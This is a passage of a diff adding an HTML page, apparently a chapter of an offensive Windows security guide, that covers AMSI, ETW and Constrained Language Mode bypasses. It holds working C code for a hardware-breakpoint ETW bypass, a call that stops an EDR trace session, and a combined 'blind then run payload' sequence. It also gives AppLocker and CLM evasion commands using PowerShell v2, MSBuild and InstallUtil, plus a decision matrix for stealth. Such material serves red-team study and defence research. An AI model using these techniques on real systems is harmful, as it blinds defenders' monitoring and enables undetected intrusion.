+<span class="w">    </span><span class="n">ctx</span><span class="p">.</span><span class="n">ContextFlags</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CONTEXT_DEBUG_REGISTERS</span><span class="p">;</span>
+<span class="w">    </span><span class="n">GetThreadContext</span><span class="p">(</span><span class="n">GetCurrentThread</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// Use DR1 (DR0 might be used for AMSI bypass)</span>
+<span class="w">    </span><span class="n">ctx</span><span class="p">.</span><span class="n">Dr1</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD64</span><span class="p">)</span><span class="n">pEtwEventWrite</span><span class="p">;</span>
+<span class="w">    </span><span class="n">ctx</span><span class="p">.</span><span class="n">Dr7</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">ctx</span><span class="p">.</span><span class="n">Dr7</span><span class="w"> </span><span class="o">&amp;</span><span class="w"> </span><span class="o">~</span><span class="mh">0xF0</span><span class="p">)</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="mh">0x4</span><span class="p">;</span><span class="w">    </span><span class="c1">// Enable DR1</span>
+
+<span class="w">    </span><span class="n">SetThreadContext</span><span class="p">(</span><span class="n">GetCurrentThread</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="n">LONG</span><span class="w"> </span><span class="n">CALLBACK</span><span class="w"> </span><span class="n">EtwBreakpointHandler</span><span class="p">(</span><span class="n">EXCEPTION_POINTERS</span><span class="w"> </span><span class="o">*</span><span class="n">ep</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ExceptionRecord</span><span class="o">-&gt;</span><span class="n">ExceptionCode</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">EXCEPTION_SINGLE_STEP</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">pEtwEventWrite</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetProcAddress</span><span class="p">(</span>
+<span class="w">            </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"EtwEventWrite"</span><span class="p">);</span>
+
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">((</span><span class="kt">void</span><span class="o">*</span><span class="p">)</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rip</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">pEtwEventWrite</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rax</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w">  </span><span class="c1">// STATUS_SUCCESS</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rip</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD64</span><span class="o">*</span><span class="p">)</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rsp</span><span class="p">;</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rsp</span><span class="w"> </span><span class="o">+=</span><span class="w"> </span><span class="mi">8</span><span class="p">;</span>
+<span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="n">EXCEPTION_CONTINUE_EXECUTION</span><span class="p">;</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">EXCEPTION_CONTINUE_SEARCH</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h3 id="4-etw-provider-patching">4. ETW Provider Patching</h3>
+<p>Each ETW provider has an enable flag. Set the provider's enable flag to 0:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Every provider has a REGHANDLE with an internal structure</span>
+<span class="c1">// that includes an "IsEnabled" flag.</span>
+<span class="c1">// Patching this flag disables the provider without patching any code.</span>
+
+<span class="c1">// The .NET runtime provider's REGHANDLE can be found by searching</span>
+<span class="c1">// clr.dll / coreclr.dll's data section for the provider GUID.</span>
+<span class="c1">// Set the enabled flag to 0 → no events generated.</span>
+</code></pre></div>
+
+<p>This is provider-specific and requires finding internal structures, but it's stealthier than code patching because no code bytes are modified.</p>
+<h3 id="5-etw-session-disruption">5. ETW Session Disruption</h3>
+<p>ETW events flow through sessions (trace sessions). Disrupting the session prevents events from reaching consumers:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Stop the specific trace session that the EDR is consuming</span>
+<span class="c1">// Requires knowing the session name</span>
+
+<span class="n">EVENT_TRACE_PROPERTIES</span><span class="w"> </span><span class="n">props</span><span class="p">;</span>
+<span class="n">memset</span><span class="p">(</span><span class="o">&amp;</span><span class="n">props</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">props</span><span class="p">));</span>
+<span class="n">props</span><span class="p">.</span><span class="n">Wnode</span><span class="p">.</span><span class="n">BufferSize</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">props</span><span class="p">);</span>
+
+<span class="c1">// Stop the session (requires admin)</span>
+<span class="n">ControlTraceA</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="s">"EDR_Session_Name"</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">props</span><span class="p">,</span><span class="w"> </span><span class="n">EVENT_TRACE_CONTROL_STOP</span><span class="p">);</span>
+</code></pre></div>
+
+<p>Requires administrator privileges and knowing the EDR's session name. Very noisy.</p>
+<h3 id="6-etw-thread-patching-per-thread-disable">6. ETW Thread Patching (Per-Thread Disable)</h3>
+<p>Each thread has a flag in the TEB that controls whether ETW events are generated:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// TEB offset for EtwTraceData varies by Windows version</span>
+<span class="c1">// Setting it to NULL can prevent per-thread ETW event generation</span>
+
+<span class="c1">// This is fragile and version-dependent</span>
+</code></pre></div>
+
+<h2 id="combining-amsi-and-etw-bypasses">Combining AMSI and ETW Bypasses</h2>
+<p>For a PowerShell or .NET attack, you need to bypass both:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Complete bypass sequence:</span>
+
+<span class="c1">// 1. Bypass ETW first (prevents logging of subsequent operations)</span>
+<span class="n">PatchEtwEventWrite</span><span class="p">();</span>
+<span class="c1">// OR hardware breakpoint:</span>
+<span class="n">SetHWBP_ETW</span><span class="p">();</span>
+
+<span class="c1">// 2. Bypass AMSI (prevents content scanning)</span>
+<span class="n">PatchAmsiScanBuffer</span><span class="p">();</span>
+<span class="c1">// OR hardware breakpoint:</span>
+<span class="n">SetHWBP_AMSI</span><span class="p">();</span>
+
+<span class="c1">// 3. Now run your PowerShell/C# payload</span>
+<span class="c1">//    - No ETW events generated (script block logging blinded)</span>
+<span class="c1">//    - No AMSI scanning (content not inspected)</span>
+<span class="c1">//    - EDR user-mode visibility: significantly reduced</span>
+
+<span class="c1">// But remember:</span>
+<span class="c1">// - Kernel ETW (Threat Intelligence provider) still sees syscalls</span>
+<span class="c1">// - Kernel callbacks still fire for process/thread/image events</span>
+<span class="c1">// - EDR's ntdll hooks still intercept API calls</span>
+<span class="c1">// - This only blinds user-mode telemetry in THIS process</span>
+</code></pre></div>
+
+<h2 id="constrained-language-mode-bypass">Constrained Language Mode Bypass</h2>
+<p>CLM restricts PowerShell's capabilities. Bypassing it allows full-featured PowerShell execution.</p>
+<h3 id="1-powershell-version-downgrade">1. PowerShell Version Downgrade</h3>
+<p>PowerShell v2 doesn't support CLM:</p>
+<div class="highlight"><pre><span></span><code><span class="c"># Launch PowerShell v2 (requires .NET 2.0/3.5 installed)</span>
+<span class="n">powershell</span><span class="p">.</span><span class="n">exe</span> <span class="n">-Version</span> <span class="n">2</span> <span class="n">-Command</span> <span class="s2">"your script here"</span>
+</code></pre></div>
+
+<p>Usually blocked on hardened systems (old .NET versions removed).</p>
+<h3 id="2-custom-powershell-runspace">2. Custom PowerShell Runspace</h3>
+<p>Build a C# application that hosts its own PowerShell runspace without CLM:</p>
+<div class="highlight"><pre><span></span><code><span class="k">using</span><span class="w"> </span><span class="nn">System.Management.Automation</span><span class="p">;</span>
+<span class="k">using</span><span class="w"> </span><span class="nn">System.Management.Automation.Runspaces</span><span class="p">;</span>
+
+<span class="c1">// Create a runspace that doesn't enforce CLM</span>
+<span class="n">Runspace</span><span class="w"> </span><span class="n">rs</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">RunspaceFactory</span><span class="p">.</span><span class="n">CreateRunspace</span><span class="p">();</span>
+<span class="n">rs</span><span class="p">.</span><span class="n">Open</span><span class="p">();</span>
+
+<span class="n">PowerShell</span><span class="w"> </span><span class="n">ps</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">PowerShell</span><span class="p">.</span><span class="n">Create</span><span class="p">();</span>
+<span class="n">ps</span><span class="p">.</span><span class="n">Runspace</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">rs</span><span class="p">;</span>
+<span class="n">ps</span><span class="p">.</span><span class="n">AddScript</span><span class="p">(</span><span class="s">"$ExecutionContext.SessionState.LanguageMode"</span><span class="p">);</span>
+<span class="c1">// Returns: FullLanguage</span>
+</code></pre></div>
+
+<p>This works because CLM is enforced by the PowerShell host (powershell.exe) based on AppLocker/WDAC policy. A custom host may not enforce it.</p>
+<h3 id="3-writable-allowed-directory-abuse">3. Writable + Allowed Directory Abuse</h3>
+<p>AppLocker rules often allow execution from specific paths. If any of these paths is writable:</p>
+<div class="highlight"><pre><span></span><code>C:\Windows\Temp          ← sometimes writable
+C:\Windows\Tasks         ← sometimes writable
+C:\Windows\tracing       ← sometimes writable
+C:\Windows\System32\spool\drivers\color ← writable by default
+</code></pre></div>
+
+<p>Copy your script or binary to an allowed path and execute from there. The script runs in Full Language Mode because AppLocker considers it trusted.</p>
+<h3 id="4-msbuild-installutil-execution">4. MSBuild / InstallUtil Execution</h3>
+<p>Microsoft-signed binaries that execute arbitrary code:</p>
+<div class="highlight"><pre><span></span><code><span class="c1"># MSBuild - executes inline C# from a .csproj file</span>
+C:<span class="se">\W</span>indows<span class="se">\M</span>icrosoft.NET<span class="se">\F</span>ramework64<span class="se">\v</span><span class="m">4</span>.0.30319<span class="se">\M</span>SBuild.exe<span class="w"> </span>payload.csproj
+
+<span class="c1"># InstallUtil - executes a .NET assembly's installer</span>
+C:<span class="se">\W</span>indows<span class="se">\M</span>icrosoft.NET<span class="se">\F</span>ramework64<span class="se">\v</span><span class="m">4</span>.0.30319<span class="se">\I</span>nstallUtil.exe<span class="w"> </span>/logfile<span class="o">=</span><span class="w"> </span>/LogToConsole<span class="o">=</span><span class="nb">false</span><span class="w"> </span>/U<span class="w"> </span>payload.exe
+</code></pre></div>
+
+<p>These bypass CLM because they're not PowerShell - they're compiled .NET execution. They bypass AppLocker because they're Microsoft-signed binaries in trusted locations.</p>
+<h3 id="5-switch-to-compiled-tools">5. Switch to Compiled Tools</h3>
+<p>The simplest bypass: don't use PowerShell. Use compiled C#/.NET tools:</p>
+<ul>
+<li>Rubeus instead of PowerShell Kerberos scripts</li>
+<li>Seatbelt instead of PowerShell enumeration</li>
+<li>SharpHound instead of PowerShell BloodHound collectors</li>
+</ul>
+<p>CLM restricts PowerShell, not compiled executables.</p>
+<h2 id="the-kernel-mode-limitation">The Kernel-Mode Limitation</h2>
+<p>Every bypass in this chapter operates in <strong>user mode</strong>. They blind user-mode providers and hooks, but kernel-mode telemetry remains:</p>
+<div class="highlight"><pre><span></span><code>Bypassed (user mode):
+  ✓ PowerShell script block logging (ETW patch)
+  ✓ .NET assembly load events (ETW patch)
+  ✓ AMSI content scanning (AMSI patch)
+  ✓ User-mode ETW providers
+
+NOT bypassed (kernel mode):
+  ✗ Microsoft-Windows-Threat-Intelligence ETW provider
+  ✗ Kernel callbacks (PsSetCreateProcessNotifyRoutineEx, etc.)
+  ✗ Object callbacks (ObRegisterCallbacks)
+  ✗ Minifilter file monitoring
+  ✗ Sysmon kernel driver events
+  ✗ Kernel-mode ETW providers
+</code></pre></div>
+
+<p>For kernel-mode bypass, you need kernel access - see Chapter 08 (BYOVD, kernel exploits).</p>
+<h2 id="bypass-decision-matrix">Bypass Decision Matrix</h2>
+<table>
+<thead>
+<tr>
+<th>Scenario</th>
+<th>AMSI Bypass</th>
+<th>ETW Bypass</th>
+<th>Additional</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Running PowerShell scripts</td>
+<td>Patch AmsiScanBuffer</td>
+<td>Patch EtwEventWrite</td>
+<td>Disable Script Block Logging</td>
+</tr>
+<tr>
+<td>Loading .NET assemblies (Rubeus, etc.)</td>
+<td>AMSI patch (CLR integration)</td>
+<td>ETW patch (.NET Runtime provider)</td>
+<td>Consider compiled EXE instead</td>
+</tr>
+<tr>
+<td>Running in CLM</td>
+<td>CLM bypass first (MSBuild, runspace)</td>
+<td>Then AMSI + ETW</td>
+<td>Or use compiled tools</td>
+</tr>
+<tr>
+<td>Maximum stealth</td>
+<td>Hardware breakpoints (no memory patches)</td>
+<td>Hardware breakpoints</td>
+<td>Limited by 4 debug registers</td>
+</tr>
+<tr>
+<td>Quick and dirty (CTF/lab)</td>
+<td>amsiInitFailed reflection</td>
+<td>Not needed</td>
+<td>Fast, but immediately detected in real scenarios</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ol>
+<li>AMSI and ETW are complementary defenses - bypass both for full user-mode blindness</li>
+<li>Memory patching (AmsiScanBuffer, EtwEventWrite) is the simplest approach but detectable via integrity checks</li>
+<li>Hardware breakpoint bypasses are stealthier - no memory modification - but limited to 4 breakpoints (shared with AMSI)</li>
+<li>All user-mode bypasses have a hard limit: kernel-mode ETW and callbacks remain fully operational</li>
+<li>CLM is a PowerShell-specific defense - bypass via compiled tools, custom runspaces, or trusted binary abuse</li>
+<li>Bypass ETW before AMSI - ETW might log the AMSI bypass itself</li>
+<li>In practice, switching from PowerShell to compiled C# tools eliminates the need for most of these bypasses</li>
+</ol>
+  </article>
+  <nav class="pager"><a class="prev" href="17-sleep-obfuscation.html"><span class="dir">&#8592; Previous</span><span class="ttl">Sleep Obfuscation</span></a><a class="next" href="19-c2-frameworks.html"><span class="dir">Next &#8594;</span><span class="ttl">C2 Frameworks &amp; Infrastructure</span></a></nav>
+</main>
+<aside class="rail-right"><div class="label">On this page</div><nav><a href="#amsi-bypass-compilation" class="h2">AMSI Bypass Compilation</a>
+<a href="#1-amsiscanbuffer-memory-patch" class="h3">1. AmsiScanBuffer Memory Patch</a>
+<a href="#2-amsiopensession-patch" class="h3">2. AmsiOpenSession Patch</a>
+<a href="#3-amsiinitfailed-flag-powershell-specific" class="h3">3. amsiInitFailed Flag (PowerShell-Specific)</a>
+<a href="#4-hardware-breakpoint-amsi-bypass" class="h3">4. Hardware Breakpoint AMSI Bypass</a>
+<a href="#5-forcing-amsidll-unload" class="h3">5. Forcing amsi.dll Unload</a>
+<a href="#6-amsi-provider-deregistration" class="h3">6. AMSI Provider Deregistration</a>
+<a href="#7-amsi-bypass-via-clr-patching-net" class="h3">7. AMSI Bypass via CLR Patching (.NET)</a>
+<a href="#etw-bypass-compilation" class="h2">ETW Bypass Compilation</a>
+<a href="#1-etweventwrite-patch" class="h3">1. EtwEventWrite Patch</a>
+<a href="#2-nttraceevent-nttracecontrol-patch" class="h3">2. NtTraceEvent / NtTraceControl Patch</a>
+<a href="#3-hardware-breakpoint-etw-bypass" class="h3">3. Hardware Breakpoint ETW Bypass</a>
+<a href="#4-etw-provider-patching" class="h3">4. ETW Provider Patching</a>
+<a href="#5-etw-session-disruption" class="h3">5. ETW Session Disruption</a>
+<a href="#6-etw-thread-patching-per-thread-disable" class="h3">6. ETW Thread Patching (Per-Thread Disable)</a>
+<a href="#combining-amsi-and-etw-bypasses" class="h2">Combining AMSI and ETW Bypasses</a>
+<a href="#constrained-language-mode-bypass" class="h2">Constrained Language Mode Bypass</a>
+<a href="#1-powershell-version-downgrade" class="h3">1. PowerShell Version Downgrade</a>
+<a href="#2-custom-powershell-runspace" class="h3">2. Custom PowerShell Runspace</a>
+<a href="#3-writable-allowed-directory-abuse" class="h3">3. Writable + Allowed Directory Abuse</a>
+<a href="#4-msbuild-installutil-execution" class="h3">4. MSBuild / InstallUtil Execution</a>
+<a href="#5-switch-to-compiled-tools" class="h3">5. Switch to Compiled Tools</a>
+<a href="#the-kernel-mode-limitation" class="h2">The Kernel-Mode Limitation</a>
+<a href="#bypass-decision-matrix" class="h2">Bypass Decision Matrix</a>
+<a href="#key-takeaways" class="h2">Key Takeaways</a></nav></aside>
+</div>
+<footer class="foot">
+  <span>&copy; 2026 Malek Abbes</span>
+  <span class="disclaimer">For authorised testing, lab study, and CTFs only. Run these techniques
+  only against systems you own or have written permission to test.</span>
+  <span><a href="https://github.com/xMalekk/windows-internals">Source on GitHub</a> &middot; <a href="https://xmalekk.github.io/">malekabbes.dev</a></span>
+</footer>
+<script>
+(function(){
+  var bar=document.getElementById('progress');
+  var main=document.getElementById('main');
+  function onScroll(){
+    if(bar){var h=document.documentElement;
+      var sc=h.scrollTop||document.body.scrollTop;
+      var max=(h.scrollHeight-h.clientHeight)||1;
+      bar.style.width=(sc/max*100)+'%';}
+  }
+  window.addEventListener('scroll',onScroll,{passive:true});onScroll();
+  // scrollspy for right rail + left rail
+  var links=[].slice.call(document.querySelectorAll('.rail-right nav a'));
+  var heads=links.map(function(a){return document.getElementById(a.getAttribute('href').slice(1));}).filter(Boolean);
+  if(heads.length){
+    var obs=new IntersectionObserver(function(es){
+      es.forEach(function(e){
+        if(e.isIntersecting){
+          links.forEach(function(l){l.classList.remove('active');});
+          var m=document.querySelector('.rail-right nav a[href="#'+e.target.id+'"]');
+          if(m)m.classList.add('active');
+        }});
+    },{rootMargin:'-10% 0px -75% 0px'});
+    heads.forEach(function(h){obs.observe(h);});
+  }
+})();
+</script>
+</body></html>
